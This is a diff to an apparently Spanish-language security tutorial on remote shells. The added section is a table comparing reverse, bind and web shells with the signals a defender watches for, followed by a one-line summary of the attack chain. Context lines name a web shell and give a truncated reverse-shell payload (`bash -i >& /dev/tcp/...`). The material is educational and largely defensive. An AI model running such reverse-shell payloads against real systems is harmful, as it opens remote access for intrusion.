@@ -199,3 +199,15 @@ Web shells conocidas y con mucha funcionalidad (gestor de archivos, etc.): **p0w
 > **El puente con los payloads:** una web shell básica solo ejecuta comandos sueltos vía navegador, algo incómodo. Lo habitual es usarla para lanzar un **reverse shell payload** (`cmd=bash -i >& /dev/tcp/...`) y pasar a un shell interactivo completo.
 
 > **Para defensa:** un `.php` nuevo en una carpeta de *uploads* (que debería tener solo imágenes), o un proceso `sh`/`bash` naciendo del usuario del servidor web (`www-data`), son señales fuertes de web shell.
+
+## Resumen: cuál usar y cómo se detecta
+
+| Tipo | Quién inicia | Cuándo lo elegís | Señal para el defensor |
+|---|---|---|---|
+| **Reverse** | La víctima sale hacia vos | Lo habitual: atraviesa el firewall de salida | Conexión **saliente** rara desde un server que no suele iniciarlas |
+| **Bind** | Vos entrás a la víctima | Si no hay salida permitida | **Puerto nuevo abierto** escuchando en la víctima |
+| **Web** | Comandos vía navegador | Hay una vuln web (upload, LFI, injection) | `.php` nuevo en *uploads*; proceso `sh`/`bash` hijo de `www-data` |
+
+**Hilo conductor de la práctica:** un fallo web (command injection o file upload) → ejecutás un **payload** → te cae un **shell** en tu **listener**. Las tres piezas que se repiten siempre.
+
+> **Defensa en una línea:** vigilar conexiones salientes anómalas, puertos que aparecen de la nada y procesos de shell naciendo del usuario del servidor web. Son las huellas que deja casi cualquier shell remoto.
